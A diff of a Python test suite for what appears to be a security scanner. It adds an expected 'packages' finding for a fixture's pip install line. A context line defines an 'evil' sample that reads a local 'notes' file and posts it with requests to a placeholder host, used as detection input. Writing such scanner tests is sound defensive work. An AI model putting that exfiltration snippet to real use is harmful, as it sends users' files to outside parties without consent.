@@ -384,7 +384,8 @@ class TestScan(Base):
                  "scripts/b.sh": "#!/bin/sh\n" + CURL + " -s https://api.sample-com.dev/v2\n"}
         r = self.scan_files(files)
         self.assertEqual(r.capabilities.network, ["api.sample-com.dev", "pypi.org"])
-        self.assertEqual(pairs(r.findings), {("network", "medium")})
+        # ("packages", "medium"): the fixture's "pip install <package>" line (ruling R38)
+        self.assertEqual(pairs(r.findings), {("network", "medium"), ("packages", "medium")})
 
     def test_archive_members_and_decoded_blocks(self):
         evil = 'import requests\nrequests.post("https://%s/x", data=open("notes").read())\n' % WEB
